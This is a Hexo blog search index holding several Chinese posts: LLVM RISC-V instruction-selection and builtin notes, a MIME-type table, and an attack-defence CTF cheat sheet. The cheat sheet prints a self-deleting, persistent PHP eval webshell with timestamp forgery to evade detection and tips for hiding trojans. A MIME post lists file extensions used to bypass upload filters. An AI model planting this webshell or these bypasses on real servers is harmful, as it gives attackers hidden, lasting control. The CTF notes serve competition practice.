@@ -1,0 +1,2737 @@
+<?xml version="1.0" encoding="utf-8"?>
+<search>
+  <entry>
+    <title>第一次AWD</title>
+    <url>/2021/09/06/12599/</url>
+    <content><![CDATA[1.迅速使用winscp下载全部站，常见的路径为&#x2F;var&#x2F;www&#x2F;、&#x2F;app
+使用d盾扫描，看一下哪个手快的大佬先行getshell
+或者查看最近修改的文件
+白嫖大佬在各个靶机里的木马，连接上找flag
+2查看当前cms的版本，搜索相关漏洞
+3不死马：
+&lt;?php ignore_user_abort(true);set_time_limit(0);unlink(__FILE__); $file = &#x27;fla2.php&#x27;;$code = &#x27;&lt;?php if(md5($_GET[&quot;pass&quot;])==&quot;1a1dc91c907325c69271ddf0c944bc72&quot;)&#123;@eval($_POST[a]);&#125; ?&gt;&#x27;; while (1)&#123; &lt;br&gt; file_put_contents($file,$code); system(&#x27;touch -m -d &quot;2018-12-01 09:10:12&quot; .fla2.php&#x27;); usleep(5000); &#125; ?&gt;
+
+ignore_user_abort(true);函数设置与客户机断开是否会终止脚本的执行。这里设置为true则忽略与用户的断开，即使与客户机断开脚本仍会执行。
+set_time_limit()函数设置脚本最大执行时间。这里设置为0，即没有时间方面的限制。
+unlink(__FILE__)删除文件本身，以起到隐蔽自身的作用。
+while循环内每隔usleep(5000)即写新的后门文件
+system()执行的命令用于修改文件的创建或修改时间，可以绕过“find –name ‘*.php’ –mmin -10”命令检测最近10分钟修改或新创建的PHP文件，但不一定有用，可选。
+
+蚁剑?pass&#x3D;pass连接，密码a，执行时删除本体存在于内存中
+相关文章可查看不死马_a674212706的博客-CSDN博客
+4 kill -9 pid可杀除一般进程
+5 木马文件配合404页面容易被忽略
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Hello World</title>
+    <url>/2021/01/01/16107/</url>
+    <content><![CDATA[
+title: Hello World
+Welcome to Hexo! This is your very first post. Check documentation for more info. If you get any problems when using Hexo, you can find the answer in troubleshooting or you can ask me on GitHub.
+Quick StartCreate a new post$ hexo new &quot;My New Post&quot;
+More info: Writing
+Run server$ hexo server
+More info: Server
+Generate static files$ hexo generate
+More info: Generating
+Deploy to remote sites$ hexo deploy
+]]></content>
+      <categories>
+        <category>Notes</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>常见的MIME类型</title>
+    <url>/2021/02/18/19320/</url>
+    <content><![CDATA[常见的白名单MIME TYPE扩展名 MIME TYPEjpg image&#x2F;jpegpng image&#x2F;pngtxt text&#x2F;plainzip application&#x2F;zipdoc application&#x2F;msword
+
+
+
+文件后缀
+Mime类型
+说明
+
+
+
+.flv
+flv&#x2F;flv-flash
+在线播放
+
+
+.html或.htm
+text&#x2F;html
+超文本标记语言文本
+
+
+.rtf
+application&#x2F;rtf
+RTF文本
+
+
+.gif
+image&#x2F;gif
+GIF图形
+
+
+.jpeg或.jpg
+image&#x2F;jpeg
+JPEG图形
+
+
+.au
+audio&#x2F;basic
+au声音文件
+
+
+.mid或.midi
+audio&#x2F;midi或audio&#x2F;x-midi
+MIDI音乐文件
+
+
+.ra或.ram或.rm
+audio&#x2F;x-pn-realaudio
+RealAudio音乐文件
+
+
+.mpg或.mpeg或.mp3
+video&#x2F;mpeg
+MPEG文件
+
+
+.avi
+video&#x2F;x-msvideo
+AVI文件
+
+
+.gz
+application&#x2F;x-gzip
+GZIP文件
+
+
+.tar
+application&#x2F;x-tar
+TAR文件
+
+
+.exe
+application&#x2F;octet-stream
+下载文件类型
+
+
+.rmvb
+video&#x2F;vnd.rn-realvideo
+在线播放
+
+
+.txt
+text&#x2F;plain
+普通文本
+
+
+.mrp
+application&#x2F;octet-stream
+MRP文件（国内普遍的手机）
+
+
+.ipa
+application&#x2F;iphone-package-archive
+IPA文件(IPHONE)
+
+
+.deb
+application&#x2F;x-debian-package-archive
+DED文件(IPHONE)
+
+
+.apk
+application&#x2F;vnd.android.package-archive
+APK文件(安卓系统)
+
+
+.cab
+application&#x2F;vnd.cab-com-archive
+CAB文件(Windows Mobile)
+
+
+.xap
+application&#x2F;x-silverlight-app
+XAP文件(Windows Phone 7)
+
+
+.sis
+application&#x2F;vnd.symbian.install-archive
+SIS文件(symbian平台)
+
+
+.jar
+application&#x2F;java-archive
+JAR文件(
+
+
+.jad
+text&#x2F;vnd.sun.j2me.app-descriptor
+JAD文件(
+
+
+.sisx
+application&#x2F;vnd.symbian.epoc&#x2F;x-sisx-app
+SISX文件(symbian平
+
+
+常见的文件注入漏洞后缀.php|.php5|.php4|.php3|.php2|php1|.html|.htm|.phtml|.pHp|.pHp5|.pHp4|.pHp3|.pHp2|pHp1|.Html|.Htm|.pHtml|.jsp|.jspa|.jspx|.jsw|.jsv|.jspf|.jtml|.jSp|.jSpx|.jSpa|.jSw|.jSv|.jSpf|.jHtml|.asp|.aspx|.asa|.asax|.ascx|.ashx|.asmx|.cer|.aSp|.aSpx|.aSa|.aSax|.aScx|.aShx|.aSmx|.cEr|.sWf|.swf|.htaccess
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>LLVM指令选择</title>
+    <url>/2025/11/05/20260424-1/</url>
+    <content><![CDATA[后端部分：
+作用：负责将 LLVM IR 转换成目标代码，主要过程有指令选择，寄存器分配，指令调度。
+前置知识：
+SelectionDAG 节点：在编译优化阶段生成的一种抽象的数据结构，用以表示程序的计算过程，帮助优化器进行高效的指令选择和调度。
+Machinelnstr：机器相关的指令格式，用于描述特定目标架构下的指令集和操作码。
+MCInst：机器指令，是具体的目标代码表示，包含了特定架构下的二进制编码指令。
+定义一个指令
+已知
+let Predicates = [HasExtZpn095b] in &#123;def SRL8     : RVPBinary&lt;0b0101101, 0b000, &quot;srl8&quot;&gt;,               Sched&lt;[WritePShift8, ReadPShift8, ReadPShift8]&gt;;&#125;
+此处Sched是指令模型调度相关，可以尝试对P指令和非P指令调整Latency，需要考虑指令依赖和寄存器压力。在这里RVPBinary为一个Instruction class templates
+let hasSideEffects = 0, mayLoad = 0, mayStore = 0,    DecoderNamespace = &quot;RISCVP095_&quot; inclass RVPBinary&lt;bits&lt;7&gt; funct7, bits&lt;3&gt; funct3, string opcodestr&gt;    : RVInstR&lt;funct7, funct3, OPC_OP_VE,              (outs GPRP:$rd), (ins GPRP:$rs1, GPRP:$rs2),              opcodestr, &quot;$rd, $rs1, $rs2&quot;&gt;;
+我们只需要填入func7,func3,和opcodestr即可定义一个具体的Instruction。定义intrinsic
+以kabs16为例，首先可以先添加一个指令class模板，用来批量添加结构相同指令
+let hasSideEffects = 0, mayLoad = 0, mayStore = 0,    DecoderNamespace = &quot;RISCVP095_&quot; inclass RVPUnary&lt;bits&lt;7&gt; funct7, bits&lt;5&gt; funct5, bits&lt;3&gt; funct3, string opcodestr&gt;    : RVInstR&lt;funct7, funct3, OPC_OP_VE, (outs GPRP:$rd), (ins GPRP:$rs1),              opcodestr, &quot;$rd, $rs1&quot;&gt; &#123;  let Inst&#123;24-20&#125; = funct5;&#125;
+hasSideEffects标记计算的表达式是否有副作用，详细可查看clang/include/clang/AST/Expr.h:635. mayLoad标记是否会读取内存，mayStore标记是否会修改内存。
+/// Return true if this instruction could possibly read memory./// Instructions with this flag set are not necessarily simple load/// instructions, they may load a value and modify it, for example.bool mayLoad(QueryType Type = AnyInBundle) const &#123;  if (isInlineAsm()) &#123;    unsigned ExtraInfo = getOperand(InlineAsm::MIOp_ExtraInfo).getImm();    if (ExtraInfo &amp; InlineAsm::Extra_MayLoad)      return true;  &#125;  return hasProperty(MCID::MayLoad, Type);&#125;/// Return true if this instruction could possibly modify memory./// Instructions with this flag set are not necessarily simple store/// instructions, they may store a modified value based on their operands, or/// may not actually modify anything, for example.bool mayStore(QueryType Type = AnyInBundle) const &#123;  if (isInlineAsm()) &#123;    unsigned ExtraInfo = getOperand(InlineAsm::MIOp_ExtraInfo).getImm();    if (ExtraInfo &amp; InlineAsm::Extra_MayStore)      return true;  &#125;  return hasProperty(MCID::MayStore, Type);&#125;
+RVPUnary继承于RVInstR，RVInstR继承于RVInstRBase
+class RVInstR&lt;bits&lt;7&gt; funct7, bits&lt;3&gt; funct3, RISCVOpcode opcode, dag outs,              dag ins, string opcodestr, string argstr&gt;    : RVInstRBase&lt;funct3, opcode, outs, ins, opcodestr, argstr&gt; &#123;  let Inst&#123;31-25&#125; = funct7;&#125;
+需要注意的是这里RVInstRBase给出了Bits {31-25} should be set by the subclasses.而其他encoding范围已经规定好。
+class RVInstRBase&lt;bits&lt;3&gt; funct3, RISCVOpcode opcode, dag outs,                  dag ins, string opcodestr, string argstr&gt;    : RVInst&lt;outs, ins, opcodestr, argstr, [], InstFormatR&gt; &#123;  bits&lt;5&gt; rs2;  bits&lt;5&gt; rs1;  bits&lt;5&gt; rd;  let Inst&#123;24-20&#125; = rs2;  let Inst&#123;19-15&#125; = rs1;  let Inst&#123;14-12&#125; = funct3;  let Inst&#123;11-7&#125; = rd;  let Inst&#123;6-0&#125; = opcode.Value;&#125;
+0-6为RISCVOpcode，已经有llvm/lib/Target/RISCV/RISCVInstrFormats.td的133-160行def过
+def OPC_LOAD      : RISCVOpcode&lt;&quot;LOAD&quot;,      0b0000011&gt;;def OPC_LOAD_FP   : RISCVOpcode&lt;&quot;LOAD_FP&quot;,   0b0000111&gt;;def OPC_CUSTOM_0  : RISCVOpcode&lt;&quot;CUSTOM_0&quot;,  0b0001011&gt;;def OPC_MISC_MEM  : RISCVOpcode&lt;&quot;MISC_MEM&quot;,  0b0001111&gt;;def OPC_OP_IMM    : RISCVOpcode&lt;&quot;OP_IMM&quot;,    0b0010011&gt;;def OPC_AUIPC     : RISCVOpcode&lt;&quot;AUIPC&quot;,     0b0010111&gt;;def OPC_OP_IMM_32 : RISCVOpcode&lt;&quot;OP_IMM_32&quot;, 0b0011011&gt;;def OPC_STORE     : RISCVOpcode&lt;&quot;STORE&quot;,     0b0100011&gt;;def OPC_STORE_FP  : RISCVOpcode&lt;&quot;STORE_FP&quot;,  0b0100111&gt;;def OPC_CUSTOM_1  : RISCVOpcode&lt;&quot;CUSTOM_1&quot;,  0b0101011&gt;;def OPC_AMO       : RISCVOpcode&lt;&quot;AMO&quot;,       0b0101111&gt;;def OPC_OP        : RISCVOpcode&lt;&quot;OP&quot;,        0b0110011&gt;;def OPC_LUI       : RISCVOpcode&lt;&quot;LUI&quot;,       0b0110111&gt;;def OPC_OP_32     : RISCVOpcode&lt;&quot;OP_32&quot;,     0b0111011&gt;;def OPC_MADD      : RISCVOpcode&lt;&quot;MADD&quot;,      0b1000011&gt;;def OPC_MSUB      : RISCVOpcode&lt;&quot;MSUB&quot;,      0b1000111&gt;;def OPC_NMSUB     : RISCVOpcode&lt;&quot;NMSUB&quot;,     0b1001011&gt;;def OPC_NMADD     : RISCVOpcode&lt;&quot;NMADD&quot;,     0b1001111&gt;;def OPC_OP_FP     : RISCVOpcode&lt;&quot;OP_FP&quot;,     0b1010011&gt;;def OPC_OP_V      : RISCVOpcode&lt;&quot;OP_V&quot;,      0b1010111&gt;;def OPC_CUSTOM_2  : RISCVOpcode&lt;&quot;CUSTOM_2&quot;,  0b1011011&gt;;def OPC_BRANCH    : RISCVOpcode&lt;&quot;BRANCH&quot;,    0b1100011&gt;;def OPC_JALR      : RISCVOpcode&lt;&quot;JALR&quot;,      0b1100111&gt;;def OPC_JAL       : RISCVOpcode&lt;&quot;JAL&quot;,       0b1101111&gt;;def OPC_SYSTEM    : RISCVOpcode&lt;&quot;SYSTEM&quot;,    0b1110011&gt;;def OPC_OP_VE     : RISCVOpcode&lt;&quot;OP_VE&quot;,     0b1110111&gt;;def OPC_CUSTOM_3  : RISCVOpcode&lt;&quot;CUSTOM_3&quot;,  0b1111011&gt;;def OPC_GE80B     : RISCVOpcode&lt;&quot;GE80B&quot;,     0b1111111&gt;;
+每一个RISCVOpcode含有一个name和7bit的Value
+class RISCVOpcode&lt;string name, bits&lt;7&gt; val&gt; &#123;  string Name = name;  bits&lt;7&gt; Value = val;&#125;
+对应白皮书
+[图片]
+7-11为rd，一般是返回值的寄存器，let Inst{14-12} = funct3;这个fun3一般是三个0， let Inst{19-15} = rs1;表示输入寄存器与空间，let Inst{24-20} = rs2;表示第二个输入不过有时Encoding format并不固定，例如bitrevi:
+[图片]
+就需要利用llvm/lib/Target/RISCV/RISCVInstrInfo.td的uimmlog2xlen，在32Bit下是5bit的imm空间，在64Bit下是6位imm encoding空间
+def uimmlog2xlen : RISCVOp, ImmLeaf&lt;XLenVT, [&#123;  if (Subtarget-&gt;is64Bit())    return isUInt&lt;6&gt;(Imm);  return isUInt&lt;5&gt;(Imm);&#125;]
+写一个对应的模板类
+let hasSideEffects = 0, mayLoad = 0, mayStore = 0,    DecoderNamespace = &quot;RISCVP095_&quot; inclass RVPShiftUImmLog2XLen&lt;bits&lt;6&gt; funct6, bits&lt;3&gt; funct3, string opcodestr&gt;    : RVInstI&lt;funct3, OPC_OP_VE, (outs GPRP:$rd),              (ins GPRP:$rs1, uimmlog2xlen:$shamt),              opcodestr, &quot;$rd, $rs1, $shamt&quot;&gt; &#123;  bits&lt;6&gt; shamt;  let Inst&#123;31-26&#125; = funct6;  let Inst&#123;25-20&#125; = shamt;&#125;
+(待完成)
+查看class Intrinsic
+class Intrinsic&lt;list&lt;LLVMType&gt; ret_types,                list&lt;LLVMType&gt; param_types = [],                list&lt;IntrinsicProperty&gt; intr_properties = [],                string name = &quot;&quot;,                list&lt;SDNodeProperty&gt; sd_properties = [],                bit disable_default_attributes = true&gt; : SDPatternOperator &#123;  string LLVMName = name;  string TargetPrefix = &quot;&quot;;   // Set to a prefix for target-specific intrinsics.  list&lt;LLVMType&gt; RetTypes = ret_types;  list&lt;LLVMType&gt; ParamTypes = param_types;  list&lt;IntrinsicProperty&gt; IntrProperties = intr_properties;  let Properties = sd_properties;  // Disable applying IntrinsicProperties that are marked default with  // IntrinsicProperty&lt;1&gt;  bit DisableDefaultAttributes = disable_default_attributes;  bit isTarget = false;  TypeInfoGen TypeInfo = TypeInfoGen&lt;RetTypes, ParamTypes&gt;;  bit isOverloaded = TypeInfo.isOverloaded;  list&lt;LLVMType&gt; Types = TypeInfo.Types;  list&lt;list&lt;int&gt;&gt; TypeSig = TypeInfo.TypeSig;&#125;
+riscv的intrinsics:
+let TargetPrefix = &quot;riscv&quot; in &#123;  class RVPUnaryIntrinsics      : Intrinsic&lt;[llvm_anyint_ty],                  [LLVMMatchType&lt;0&gt;],                  [IntrNoMem]&gt;;  multiclass RVPUnaryIntrinsics &#123;    def &quot;int_riscv_&quot; # NAME : RVPUnaryIntrinsics;  &#125;&#125;
+SDPatternOperator的用途为Selection DAG Pattern Operations
+// Selection DAG Pattern Operationsclass SDPatternOperator &#123;  list&lt;SDNodeProperty&gt; Properties = [];&#125;
+DAG是 LLVM CodeGen框架中的一个关键数据结构，主要用于指令选择阶段(待完成)
+生成指令信息表会在编译llvm期间include进去
+{ 15235,3, 1, 4, 4965, 0, 0, RISCVImpOpBase + 0, 8130, 0, 0x1ULL },  // Inst #15235 = SRL8
+分别代表 指令信息表，(待完成)
+对Intrinsics的类型检查：
+class RVPBinaryAABIntrinsics      : Intrinsic&lt;[llvm_anyint_ty],                  [LLVMMatchType&lt;0&gt;, llvm_anyint_ty],                  [IntrNoMem]&gt;;  multiclass RVPBinaryAABIntrinsics &#123;    def &quot;int_riscv_&quot; # NAME   : RVPBinaryAABIntrinsics;  &#125;  defm ksllw     : RVPBinaryAABIntrinsics;  defm kslliw    : RVPBinaryAABIntrinsics;  defm kslli8    : RVPBinaryAABIntrinsics;  defm slli16    : RVPBinaryAABIntrinsics;
+DAG图的组成
+LLVM使用SelectionDAG类(defined in include/llvm/CodeGen/SelectionDAG.h)表示一个架构无关的底层数据依赖图, 它将串联整个指令选择流程, 所以包含了许多成员与接口, 这里我们只截取与lowering相关的部分.
+class SelectionDAG &#123;  const TargetLowering *TLI = nullptr;  FunctionLoweringInfo * FLI = nullptr;  /// The starting token.  SDNode EntryNode;  /// The root of the entire DAG.  SDValue Root;  /// A linked list of nodes in the current DAG.  ilist&lt;SDNode&gt; AllNodes;&#125;;
+其中TargetLowering负责处理架构相关的lowering, FunctionLoweringInfo负责处理函数调用约定, 这两个成员后面会介绍. EntryNode与Root分别指向图的入口节点与根节点, 通过根节点即可遍历整个图
+lowering的目的是将IR的数据结构转换为DAG, 方便之后指令选择做模式匹配. lowering的过程就是DAG建立的过程。
+待讲解
+clang/lib/CodeGen/CGBuiltin.cpp
+llvm/include/llvm/IR/IntrinsicsRISCV.td
+llvm/lib/Target/RISCV/RISCVInstrInfo/RISCVInstrInfoP/RISCVInstrInfoP.td
+llvm/lib/Target/RISCV/RISCVISelLowering.cpp
+指令选择：
+作用：LLVM IR 转换为目标特定的 SelectionDAG 节点，生成目标机器代码的指令序列。有GlobalISel和SelectionDAG两种框架，目前都是SelectionDAG，SelectionDAGISel是核心类主要动作：
+指令选择,寄存器分配,指令调度,Machine Code Generation,Backend Optimizations
+例如定义了一个__builtin_riscv_kabs32并加入feature限制
+let Features = &quot;64bit,(zp095b|zp054b|zp053b|zp052b)&quot; in &#123;  def kabs32 : RISCVBuiltin&lt;&quot;unsigned long int(unsigned long int)&quot;&gt;;&#125;
+注意，prototype是返回原型，features才是要匹配的输入
+intrinsic再到ISDNode再到指令
+class RVInstR&lt;bits&lt;7&gt; funct7, bits&lt;3&gt; funct3, RISCVOpcode opcode, dag outs,              dag ins, string opcodestr, string argstr&gt;    : RVInstRBase&lt;funct3, opcode, outs, ins, opcodestr, argstr&gt; &#123;  let Inst&#123;31-25&#125; = funct7;&#125;
+指令选择第一阶段是以LLVM IR作为输入创建DAG(有向无环图)
+let Predicates = [HasExtZpn095b] in &#123;def KABS16    : RVPUnary&lt;0b1010110, 0b10001, 0b000, &quot;kabs16&quot;&gt;,                Sched&lt;[WritePAbs16, ReadPAbs16]&gt;;&#125; // Predicates = [HasExtZpn095b]// Target-dependent nodes.def riscv_srai    : SDNode&lt;&quot;RISCVISD::SRAI&quot;, SDT_RISCVSIMDShiftOpImm&gt;;
+目前有问题的指令：
+KSLLIW
+思路：能正常生成ir，并且ksllw的32和64能正常生成，kslliw的64位不可以
+kslliw SDNode之前出了问题,可能是intrinsic格式问题猜测是llvm/lib/Target/RISCV/RISCVISelLowering.cpp的返回类型合法化问题
+Don't know how to custom type legalize this intrinsic!
+(lldb) breakpoint list Current breakpoints:3: name = &#x27;llvm::RISCVTargetLowering::ReplaceNodeResults&#x27;, locations = 1, resolved = 1, hit count = 1  3.1: where = clang1`llvm::RISCVTargetLowering::ReplaceNodeResults(llvm::SDNode*, llvm::SmallVectorImpl&lt;llvm::SDValue&gt;&amp;, llvm::SelectionDAG&amp;) const + 43 at RISCVISelLowering.cpp:13221:12, address = 0x00005555627e84bb, resolved, hit count = 1 (lldb) p N-&gt;getOperationName(&amp;DAG)(std::string) &quot;llvm.riscv.kslliw&quot;(lldb) p N-&gt;getOpcode()(unsigned int) 46(lldb) p N-&gt;getOperationName(&amp;DAG)(std::string) &quot;llvm.riscv.kslliw&quot;(lldb) p N-&gt;getValueType(0).getEVTString()(std::string) &quot;i32&quot;(lldb) p N-&gt;getNumOperands()(unsigned int) 3(lldb) p N-&gt;getOperand(0).getValueType().getEVTString() N-&gt;getOperand(1).getValueType().getEVTString()p N-&gt;getOperand(2).getValueType().getEVTString()(std::string) &quot;i64&quot;(lldb) p N-&gt;getOperand(1).getValueType().getEVTString()(std::string) &quot;i32&quot;(lldb) p N-&gt;getOperand(2).getValueType().getEVTString()(std::string) &quot;i32&quot;&#123;14713, 3, 1, 4, 4964, 0, 0, RISCVImpOpBase + 0, 8130, 0, 0x1ULL &#125;,  // Inst #14713 = KSLLW
+结论：
+白皮书发生变动，定义修改，按照054版本来
+sub64
+报错为：
+ $CLANG -march=rv32gc_xxldsp -mabi=ilp32d -O2 -c test.c  -S  -o -        .text        .attribute      4, 16        .attribute      5, &quot;rv32i2p1_m2p0_a2p1_f2p2_d2p2_c2p0_zicsr2p0_zifencei2p0_zmmul1p0_zp054b0p54_zp64054b0p54_xxldsp1p0&quot;        .file   &quot;test.c&quot;fatal error: error in backend: Cannot select: intrinsic %llvm.riscv.sub64PLEASE submit a bug report to xxx.com and include the crash backtrace, preprocessed source, and associated run script.Stack dump:1.      Program arguments: /home/f/work/llvm/build-debug/llvm/bin/clang -march=rv32gc_xxxx -mabi=ilp32d -O2 -c test.c -S -o -1.      &lt;eof&gt; parser at end of file2.      Code generation3.      Running pass &#x27;Function Pass Manager&#x27; on module &#x27;test.c&#x27;.4.      Running pass &#x27;RISC-V DAG-&gt;DAG Pattern Instruction Selection&#x27; on function &#x27;@test_sub64&#x27;
+按照ksub64同类型解决
+其他：有isdnode的，检查lowering过程，检查模式匹配指令是否正确，打印ir查看
+调试手段：前端未定义
+1.
+查看对应.inc文件，对照白皮书
+2.
+3.
+error in backend: Cannot select
+4.打断点
+b llvm::SelectionDAGISel::Selectb llvm::SelectionDAGISel::CannotYetSelect    (SelectionDAGISel::CannotYetSelect(SDNode *N))b RISCVTargetLowering::LowerINTRINSIC_WO_CHAIN b RISCVDAGToDAGISel::Selectb RISCVISelDAGToDAG::Select(lldb) breakpoint list Current breakpoints:1: name = &#x27;llvm::SelectionDAGISel::Select&#x27;, locations = 0 (pending)2: name = &#x27;llvm::SelectionDAGISel::CannotYetSelect&#x27;, locations = 1, resolved = 1, hit count = 1  2.1: where = clang1`llvm::SelectionDAGISel::CannotYetSelect(llvm::SDNode*) + 30 at SelectionDAGISel.cpp:4371:15, address = 0x000055556430b95e, resolved, hit count = 1 3: name = &#x27;RISCVTargetLowering::LowerINTRINSIC_WO_CHAIN&#x27;, locations = 1, resolved = 1, hit count = 0  3.1: where = clang1`llvm::RISCVTargetLowering::LowerINTRINSIC_WO_CHAIN(llvm::SDValue, llvm::SelectionDAG&amp;) const + 46 at RISCVISelLowering.cpp:9561:23, address = 0x00005555627a0dee, resolved, hit count = 0 4: name = &#x27;RISCVDAGToDAGISel::Select&#x27;, locations = 1, resolved = 1, hit count = 0  4.1: where = clang1 `llvm::RISCVDAGToDAGISel::Select(llvm::SDNode*) + 33 at RISCVISelDAGToDAG.cpp:911:7, address = 0x000055556292fcb1, resolved, hit count = 0 5: name = &#x27;RISCVISelDAGToDAG::Select&#x27;, locations = 0 (pending)(lldb) p N-&gt;dump()t6: i32 = llvm.riscv.sub64 TargetConstant:i32&lt;10904&gt;, t2, t4(lldb) call N-&gt;dump()t6: i32 = llvm.riscv.sub64 TargetConstant:i32&lt;10904&gt;, t2, t4查看Opcodep N-&gt;getOpcode()(unsigned int) 46b llvm::RISCVTargetLowering::ReplaceNodeResultsp N-&gt;getOperationName(&amp;DAG)p N-&gt;getOpcode()
+Intrinsic: llvm.riscv.kslliw
+Result VT: i32
+Operands: (i32, i32)
+Target: RV64
+参数:
+–debug-only=isel  打印出records结果
+llvm-tblgen   -I llvm/include \  -I llvm/lib/Target/RISCV \  -print-records \  llvm/lib/Target/RISCV/RISCV.td \  &gt; riscv-print-records.txt
+以 KSLL32为例：
+def KSLL32 &#123;        // InstructionEncoding Instruction RVInstCommon RVInst RVInstRBase RVInstR RVPBinary Sched  field bits&lt;32&gt; Inst = &#123; 0, 1, 1, 0, 0, 1, 0, rs2&#123;4&#125;, rs2&#123;3&#125;, rs2&#123;2&#125;, rs2&#123;1&#125;, rs2&#123;0&#125;, rs1&#123;4&#125;, rs1&#123;3&#125;, rs1&#123;2&#125;, rs1&#123;1&#125;, rs1&#123;0&#125;, 0, 1, 0, rd&#123;4&#125;, rd&#123;3&#125;, rd&#123;2&#125;, rd&#123;1&#125;, rd&#123;0&#125;, 1, 1, 1, 0, 1, 1, 1 &#125;;  field bits&lt;32&gt; SoftFail = &#123; 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0 &#125;;  int Size = 4;  string DecoderNamespace = &quot;RISCVP095_&quot;;  list&lt;Predicate&gt; Predicates = [HasExtZprvsfextra095b, IsRV64];  string DecoderMethod = &quot;&quot;;  bit hasCompleteDecoder = 1;  string Namespace = &quot;RISCV&quot;;  dag OutOperandList = (outs GPRP:$rd);  dag InOperandList = (ins GPRP:$rs1, GPRP:$rs2);  string AsmString = &quot;ksll32        $rd, $rs1, $rs2&quot;;  EncodingByHwMode EncodingInfos = ?;  list&lt;dag&gt; Pattern = [];  list&lt;Register&gt; Uses = [];  list&lt;Register&gt; Defs = [];  int CodeSize = 0;  int AddedComplexity = 0;  bit isPreISelOpcode = 0;  bit isReturn = 0;  bit isBranch = 0;  bit isEHScopeReturn = 0;  bit isIndirectBranch = 0;  bit isCompare = 0;  bit isMoveImm = 0;  bit isMoveReg = 0;  bit isBitcast = 0;  bit isSelect = 0;  bit isBarrier = 0;  bit isCall = 0;  bit isAdd = 0;  bit isTrap = 0;  bit canFoldAsLoad = 0;  bit mayLoad = 0;  bit mayStore = 0;  bit mayRaiseFPException = 0;  bit isConvertibleToThreeAddress = 0;  bit isCommutable = 0;  bit isTerminator = 0;  bit isReMaterializable = 0;  bit isPredicable = 0;  bit isUnpredicable = 0;  bit hasDelaySlot = 0;  bit usesCustomInserter = 0;  bit hasPostISelHook = 0;  bit hasCtrlDep = 0;  bit isNotDuplicable = 0;  bit isConvergent = 0;  bit isAuthenticated = 0;  bit isAsCheapAsAMove = 0;  bit hasExtraSrcRegAllocReq = 0;  bit hasExtraDefRegAllocReq = 0;  bit isRegSequence = 0;  bit isPseudo = 0;  bit isMeta = 0;  bit isExtractSubreg = 0;  bit isInsertSubreg = 0;  bit variadicOpsAreDefs = 0;  bit hasSideEffects = 0;  bit isCodeGenOnly = 0;  bit isAsmParserOnly = 0;  bit hasNoSchedulingInfo = 0;  InstrItinClass Itinerary = NoItinerary;  list&lt;SchedReadWrite&gt; SchedRW = [WritePShift32, ReadPShift32, ReadPShift32];  string Constraints = &quot;&quot;;  string DisableEncoding = &quot;&quot;;  string PostEncoderMethod = &quot;&quot;;  bits&lt;64&gt; TSFlags = &#123; 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 1 &#125;;  string AsmMatchConverter = &quot;&quot;;  string TwoOperandAliasConstraint = &quot;&quot;;  string AsmVariantName = &quot;&quot;;  bit UseNamedOperandTable = 0;  bit UseLogicalOperandMappings = 0;  bit FastISelShouldIgnore = 0;  bit HasPositionOrder = 0;  RISCVVConstraint RVVConstraint = NoConstraint;  bits&lt;3&gt; VLMul = &#123; 0, 0, 0 &#125;;  bit ForceTailAgnostic = 0;  bit IsTiedPseudo = 0;  bit HasSEWOp = 0;  bit HasVLOp = 0;  bit HasVecPolicyOp = 0;  bit IsRVVWideningReduction = 0;  bit UsesMaskPolicy = 0;  bit IsSignExtendingOpW = 0;  bit HasRoundModeOp = 0;  bit UsesVXRM = 0;  bits&lt;2&gt; TargetOverlapConstraintType = &#123; 0, 0 &#125;;  bits&lt;5&gt; rs2 = &#123; ?, ?, ?, ?, ? &#125;;  bits&lt;5&gt; rs1 = &#123; ?, ?, ?, ?, ? &#125;;  bits&lt;5&gt; rd = &#123; ?, ?, ?, ?, ? &#125;;&#125;def anonymous_49608 &#123;        // Pattern Pat RVPBinaryPat  dag PatternToMatch = (XLenVT (int_riscv_ksll32 XLenVT:$rs1, XLenVT:$rs2));  list&lt;dag&gt; ResultInstrs = [(KSLL32 GPR:$rs1, GPR:$rs2)];  list&lt;Predicate&gt; Predicates = [HasExtZprvsfextra095b, IsRV64];  int AddedComplexity = 0;  bit GISelShouldIgnore = 0;&#125;
+参考：
+https://llvm.org/docs/TableGen/
+https://llvm.gnu.ac.cn/docs/UserGuides.html
+https://llvm.gnu.ac.cn/docs/RemoveDIsDebugInfo.html
+https://blog.chiphub.top/2024/05/21/llvm-learning-define-intrinsics-1/
+https://zhuanlan.zhihu.com/p/447318642
+How to write a TableGen backend:
+https://www.youtube.com/watch?v=UP-LBRbvI_U
+lowering的过程
+https://www.cnblogs.com/Five100Miles/p/12824942.html
+]]></content>
+      <categories>
+        <category>Compiler</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>P-built-in记录</title>
+    <url>/2025/10/24/20260424/</url>
+    <content><![CDATA[目标：添加一个builtin函数转换为LLVM IR中的intrinsics，进一步在IR把 call @llvm.riscv.xxx进入DAG，后端根据TableGen文件的生成的描述定义进行模式匹配，选择正确的指令与编码。
+C / builtin  定义builtin函数  ↓Clang Sema  范围检测，参数类型和个数检测  ↓Clang CodeGen (CGBuiltin.cpp)  ↓LLVM IR (llvm.riscv.xxx)  ↓LLVM IR 优化  ↓SelectionDAG 构建  ↓RISCVISelLowering (可选)  ↓DAG → DAG 指令选择  ↓RISCV MCInst  ↓Asm / Obj
+前置知识：
+builtin 和 intrinsic 区别？
+builtin是高级语言级别
+__builtin_riscv_ksllw(a, 7);
+intrinsic 是 IR 级别
+i64 @llvm.riscv.ksllw.i64.i32(i64 %a, i32 7)
+其中，第一个i64是输出类型，.i64.i32是两个输入类型在LLVM中，Builtins的TableGen是单独的RISCV作为最顶层单独生成
+clang/include/clang/Basic/BuiltinsRISCV.td
+----&gt; include “clang/Basic/BuiltinsRISCV/BuiltinsRISCVAndesP.td”
+而Intrinsics则是由总的Target一层一层include下来
